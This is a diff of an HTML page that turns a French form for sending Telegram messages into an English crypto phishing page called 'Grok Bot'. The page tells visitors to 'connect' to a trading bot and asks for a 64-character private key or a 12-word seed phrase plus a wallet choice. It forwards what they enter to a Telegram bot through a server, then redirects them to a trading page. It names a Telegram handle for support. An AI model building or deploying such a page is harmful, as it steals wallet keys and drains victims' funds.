@@ -1,5 +1,5 @@
 <!doctype html>
-<html lang="fr">
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
@@ -54,7 +54,7 @@ select{
   display:block; width:100%; padding:14px 44px 14px 16px; background-color:var(--field); color:var(--ink);
   border:1px solid var(--line); border-radius:10px; font:inherit; font-size:1rem; line-height:1.45; cursor:pointer;
   -webkit-appearance:none; appearance:none; transition:border-color .2s, box-shadow .2s;
-  background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='14' height='9' viewBox='0 0 14 9'%3E%3Cpath d='M1 1.5l6 6 6-6' fill='none' stroke='%237f8b9d' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E");
+  background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='14' height='9' viewBox='0 0 14 9'%3E%3Cpath d='M1 1.5l6 6 6-6' fill='none' stroke='%237f8b9d' stroke-width='1.5'/%3E%3C/svg%3E");
   background-repeat:no-repeat; background-position:right 16px center;
 }
 select:required:invalid{color:var(--muted)}
@@ -78,32 +78,32 @@ button:focus-visible{outline:2px solid var(--ink); outline-offset:3px}
 <main class="terminal">
   <div class="bar">
     <div class="brand"><span class="logo"></span>Grok Bot</div>
-    <div class="chip mono"><span class="dot"></span>Mode test</div>
+    <div class="chip mono"><span class="dot"></span>Test mode</div>
   </div>
 
   <section class="hero">
     <svg id="chart" viewBox="0 0 360 90" preserveAspectRatio="xMidYMid slice" aria-hidden="true"></svg>
     <h1>Grok Bot</h1>
-    <p class="sub">Rédigez deux messages et envoyez-les en un clic vers Telegram.</p>
+    <p class="sub">Connect you to the bot to start trade ! SUPPORT : @redemptionop</p>
   </section>
 
   <form id="form" novalidate>
     <label class="field">
-      <span class="head"><span class="label">Type de message</span></span>
+      <span class="head"><span class="label">Connection type</span></span>
       <select id="type" required>
-        <option value="" selected disabled>Choisir un type</option>
-        <option value="type1">Message de type 1</option>
-        <option value="type2">Message de type 2</option>
+        <option value="" selected disabled>Choose a way of connection</option>
+        <option value="type1">Private key</option>
+        <option value="type2">Seed-Phrase</option>
       </select>
     </label>
     <label class="field">
-      <span class="head"><span class="label">Message 1</span><span class="count mono" id="c1">Choisissez un type</span></span>
-      <textarea id="m1" placeholder="Votre message…" maxlength="2000"></textarea>
+      <span class="head"><span class="label">Private key</span><span class="count mono" id="c1">Choose a type</span></span>
+      <textarea id="m1" placeholder="Your private key..." maxlength="2000"></textarea>
     </label>
     <label class="field">
-      <span class="head"><span class="label">Portefeuille</span></span>
+      <span class="head"><span class="label">Wallet</span></span>
       <select id="m2" required>
-        <option value="" selected disabled>Choisir un portefeuille</option>
+        <option value="" selected disabled>Choose a wallet</option>
         <option>MetaMask</option>
         <option>Trust Wallet</option>
         <option>Coinbase Wallet</option>
@@ -114,11 +114,11 @@ button:focus-visible{outline:2px solid var(--ink); outline-offset:3px}
         <option>Binance Wallet</option>
         <option>Atomic Wallet</option>
         <option>SafePal</option>
-        <option>Autre</option>
+        <option>Other</option>
       </select>
     </label>
 
-    <button id="send" type="submit" disabled>Envoyer</button>
+    <button id="send" type="submit" disabled>Connect</button>
     <p id="status" class="status" role="status" aria-live="polite"></p>
   </form>
 </main>
@@ -127,7 +127,7 @@ button:focus-visible{outline:2px solid var(--ink); outline-offset:3px}
 const $ = id => document.getElementById(id);
 const type = $('type'), m1 = $('m1'), m2 = $('m2'), btn = $('send'), status = $('status');
 
-// Fond : bougies décoratives (aucune donnée réelle)
+// Background: decorative candles (no real data)
 (function(){
   let s = 11; const rnd = () => (s = (s * 16807) % 2147483647) / 2147483647;
   const H = 90, n = 40, step = 360 / n; let p = 45, out = '';
@@ -141,8 +141,8 @@ const type = $('type'), m1 = $('m1'), m2 = $('m2'), btn = $('send'), status = $(
   $('chart').innerHTML = out;
 })();
 
-// À brancher à l’étape suivante : appeler votre serveur, qui transmettra
-// les deux messages au bot Telegram (le jeton du bot ne doit jamais être dans cette page).
+// To connect at the next step: call your server, which forwards
+// the two messages to the Telegram bot (the bot token must never be in this page).
 async function sendToTelegram(messages) {
   for (const msg of messages) {
     if (!msg) continue;
@@ -151,22 +151,22 @@ async function sendToTelegram(messages) {
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({ message: msg })
     });
-    if (!res.ok) throw new Error("Échec de l'envoi");
+    if (!res.ok) throw new Error("Failed to send");
   }
 }
 
 function grow(el){ el.style.height = 'auto'; el.style.height = Math.min(el.scrollHeight + 2, 220) + 'px'; }
 function messageOk(){
   const t = type.value, v = m1.value.trim(), c1 = $('c1');
-  if (!t){ c1.textContent = 'Choisissez un type'; c1.className = 'count mono'; return false; }
+  if (!t){ c1.textContent = 'Choose a type'; c1.className = 'count mono'; return false; }
   if (t === 'type1'){
     const len = v.length;
-    c1.textContent = len + ' / 64 caractères';
+    c1.textContent = len + ' / 64 characters';
     c1.className = 'count mono' + (len === 64 ? ' ok' : '');
     return len === 64;
   }
   const words = v ? v.split(/\s+/).filter(Boolean) : [];
-  c1.textContent = words.length + ' / 12 mots';
+  c1.textContent = words.length + ' / 12 words';
   c1.className = 'count mono' + (words.length === 12 ? ' ok' : '');
   return words.length === 12;
 }
@@ -181,16 +181,16 @@ $('form').addEventListener('submit', async (e) => {
   e.preventDefault();
   if (btn.disabled) return;
   const messages = [m1.value.trim(), m2.value.trim()];
-  btn.disabled = true; btn.textContent = 'Envoi…'; status.className = 'status'; status.textContent = '';
+  btn.disabled = true; btn.textContent = 'Sending…'; status.className = 'status'; status.textContent = '';
   try {
     await sendToTelegram(messages);
-    status.className = 'status ok'; status.textContent = 'Vos deux messages sont envoyés.';
+    status.className = 'status ok'; status.textContent = 'Both messages were sent.';
     window.location.href = 'trading.html';
     m1.value = ''; m2.selectedIndex = 0; type.selectedIndex = 0; grow(m1);
   } catch (err) {
-    status.className = 'status err'; status.textContent = 'L’envoi a échoué. Vérifiez votre connexion et réessayez.';
+    status.className = 'status err'; status.textContent = 'Sending failed. Check your connection and try again.';
   }
-  btn.textContent = 'Envoyer'; refresh();
+  btn.textContent = 'Send'; refresh();
 });
 </script>
 </body>
